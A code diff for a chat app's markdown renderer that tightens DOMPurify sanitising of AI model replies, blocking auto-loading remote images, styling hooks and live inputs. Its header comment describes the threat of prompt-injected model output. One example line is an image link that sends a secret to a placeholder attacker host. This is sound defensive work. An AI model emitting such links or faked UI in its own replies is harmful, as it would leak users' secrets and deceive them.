@@ -1,31 +1,76 @@
-import DOMPurify from 'dompurify';
-import { Marked } from 'marked';
+import { API_PREFIX } from '@opentruffle/shared';
+import DOMPurify, { type DOMPurify as Purifier } from 'dompurify';
+import { Marked, type Tokens } from 'marked';
 
 /**
- * Markdown for assistant messages. Model output is untrusted: it is rendered with marked and
- * sanitised with DOMPurify before it reaches the DOM. Links open outside the PWA.
+ * Markdown for assistant messages. Model output is untrusted (§9: it can be steered by ingested
+ * content), so it is rendered with marked and sanitised with DOMPurify before it reaches the DOM:
+ *
+ * - Nothing loads without a click. Images are shown only from the box's own attachment store;
+ *   a remote image becomes a plain link, so `![](https://attacker/?d=<secret>)` cannot
+ *   exfiltrate anything just by being rendered (and the browser is not behind the box's
+ *   air-gap firewall).
+ * - No styling hooks. `class` survives only as `language-*` on `<code>`, `style`/`id`/`data-*`
+ *   never do, so a reply cannot reuse the app's own utility classes to draw a fake approval or
+ *   login screen over the UI.
+ * - `<input>` is only ever a disabled checkbox (GFM task lists).
  */
 
-const marked = new Marked({ gfm: true, breaks: true, async: false });
+const ATTACHMENT_PREFIX = `${API_PREFIX}/attachments/`;
 
-let hooked = false;
-function ensureHooks() {
-  if (hooked) return;
-  hooked = true;
-  DOMPurify.addHook('afterSanitizeAttributes', (node) => {
-    if (node.tagName === 'A') {
-      const href = node.getAttribute('href') ?? '';
-      if (/^https?:/i.test(href) || href.startsWith('mailto:')) {
-        node.setAttribute('target', '_blank');
-        node.setAttribute('rel', 'noopener noreferrer');
-      }
-    }
-    if (node.tagName === 'IMG') {
-      node.setAttribute('loading', 'lazy');
-      node.setAttribute('decoding', 'async');
-    }
-  });
+/** Image sources that may load automatically: same-origin attachment URLs only. */
+export function isLocalImageSrc(src: string): boolean {
+  if (!src.startsWith(ATTACHMENT_PREFIX)) return false;
+  const rest = src.slice(ATTACHMENT_PREFIX.length);
+  return /^[A-Za-z0-9_-]+(?:\/thumb)?$/.test(rest);
 }
+
+/** The only `class` values kept: a fenced code block's language. */
+export function isAllowedClass(tagName: string, value: string): boolean {
+  return tagName.toUpperCase() === 'CODE' && /^language-[\w+#-]{1,40}$/.test(value.trim());
+}
+
+/** Outbound links built from model or connector data (link previews, citations): http(s) only. */
+export function isHttpUrl(href: string): boolean {
+  return /^https?:\/\//i.test(href.trim());
+}
+
+const escapeHtml = (s: string) =>
+  s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;').replace(/"/g, '&quot;').replace(/'/g, '&#39;');
+
+function hostOf(href: string): string | null {
+  try {
+    return new URL(href).hostname.replace(/^www\./, '');
+  } catch {
+    return null;
+  }
+}
+
+/** `![alt](src)`: local attachments render inline; anything else becomes a link to click. */
+export function renderImageToken({ href, title, text }: Pick<Tokens.Image, 'href' | 'title' | 'text'>): string {
+  const alt = text.trim();
+  const titleAttr = title ? ` title="${escapeHtml(title)}"` : '';
+  if (isLocalImageSrc(href)) {
+    return `<img src="${escapeHtml(href)}" alt="${escapeHtml(alt)}"${titleAttr}>`;
+  }
+  if (/^https?:/i.test(href)) {
+    const host = hostOf(href);
+    const label = alt ? `Image: ${alt}` : host ? `Image from ${host}` : 'Image';
+    return `<a href="${escapeHtml(href)}" title="${escapeHtml(title || 'Remote image, not loaded automatically')}">${escapeHtml(label)}</a>`;
+  }
+  return alt ? escapeHtml(alt) : '';
+}
+
+const marked = new Marked({
+  gfm: true,
+  breaks: true,
+  async: false,
+  renderer: {
+    image(token: Tokens.Image) {
+      return renderImageToken(token);
+    },
+  },
+});
 
 const PURIFY = {
   ALLOWED_TAGS: [
@@ -63,13 +108,47 @@ const PURIFY = {
     'sub',
   ],
   ALLOWED_ATTR: ['href', 'title', 'src', 'alt', 'type', 'checked', 'disabled', 'align', 'start', 'class'],
+  ALLOW_DATA_ATTR: false,
+  ALLOW_ARIA_ATTR: false,
   ALLOWED_URI_REGEXP: /^(?:https?:|mailto:|\/api\/attachments\/|#)/i,
 };
 
+let instance: Purifier | null = null;
+
+/** A private DOMPurify instance, so these hooks never leak into other sanitiser users. */
+function purifier(): Purifier {
+  if (instance) return instance;
+  const p = DOMPurify(window);
+  p.addHook('uponSanitizeAttribute', (node, data) => {
+    const tag = node.tagName;
+    if (data.attrName === 'class' && !isAllowedClass(tag, data.attrValue)) data.keepAttr = false;
+    if (data.attrName === 'src' && (tag !== 'IMG' || !isLocalImageSrc(data.attrValue.trim()))) data.keepAttr = false;
+    if (data.attrName === 'href' && tag !== 'A') data.keepAttr = false;
+  });
+  p.addHook('afterSanitizeAttributes', (node) => {
+    if (node.tagName === 'A') {
+      const href = node.getAttribute('href') ?? '';
+      if (/^https?:/i.test(href) || href.startsWith('mailto:')) {
+        node.setAttribute('target', '_blank');
+        node.setAttribute('rel', 'noopener noreferrer');
+      }
+    }
+    if (node.tagName === 'IMG') {
+      node.setAttribute('loading', 'lazy');
+      node.setAttribute('decoding', 'async');
+    }
+    if (node.tagName === 'INPUT') {
+      node.setAttribute('type', 'checkbox');
+      node.setAttribute('disabled', '');
+    }
+  });
+  instance = p;
+  return p;
+}
+
 export function renderMarkdown(src: string): string {
-  ensureHooks();
   const html = marked.parse(src) as string;
-  return DOMPurify.sanitize(html, PURIFY) as unknown as string;
+  return purifier().sanitize(html, PURIFY) as unknown as string;
 }
 
 /**
